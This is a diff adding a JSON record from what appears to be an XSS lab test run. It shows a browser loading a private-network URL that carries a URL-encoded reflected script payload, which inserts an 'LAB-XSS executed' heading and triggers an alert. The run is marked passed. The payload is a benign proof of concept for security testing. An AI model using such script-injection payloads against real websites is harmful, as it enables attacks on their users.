@@ -1,0 +1,15 @@
+{
+  "mode": "baseline",
+  "browser": "Chrome/159.0.8154.112",
+  "url": "http://192.168.190.138/xss?q=%3Cscript%3Edocument.body.insertAdjacentHTML(%22afterbegin%22%2C%22%3Ch1%3ELAB-XSS%20executed%3C%2Fh1%3E%22)%3Balert(%22LAB-XSS%22)%3C%2Fscript%3E",
+  "status": 200,
+  "dialogs": [
+    {
+      "type": "alert",
+      "message": "LAB-XSS",
+      "url": "http://192.168.190.138/xss?q=%3Cscript%3Edocument.body.insertAdjacentHTML(%22afterbegin%22%2C%22%3Ch1%3ELAB-XSS%20executed%3C%2Fh1%3E%22)%3Balert(%22LAB-XSS%22)%3C%2Fscript%3E"
+    }
+  ],
+  "bodyText": "LAB-XSS executed\nMessage",
+  "passed": true
+}
